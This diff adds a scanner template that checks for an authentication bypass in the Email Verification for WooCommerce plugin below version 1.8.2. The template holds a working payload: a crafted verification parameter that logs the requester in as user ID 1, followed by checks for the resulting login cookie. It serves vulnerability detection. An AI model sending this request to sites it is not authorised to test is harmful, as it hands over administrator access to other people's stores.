@@ -1,0 +1,35 @@
+id: wp-woocommerce-email-verification
+info:
+  name: Email Verification for WooCommerce < 1.8.2 - Loose Comparison to Authentication Bypass
+  severity: critical
+  tags:
+  - woocommerce
+  - wp
+  - wpscan
+  - wordpress
+  - wp-plugin
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/my-account/?alg_wc_ev_verify_email=eyJpZCI6MSwiY29kZSI6MH0='
+  - '{{BaseURL}}/?alg_wc_ev_verify_email=eyJpZCI6MSwiY29kZSI6MH0='
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: header
+    condition: or
+    regex:
+    - wordpress_logged_in_[a-z0-9]{32}
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Your account has been activated!
+    - From your account dashboard you can view your
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
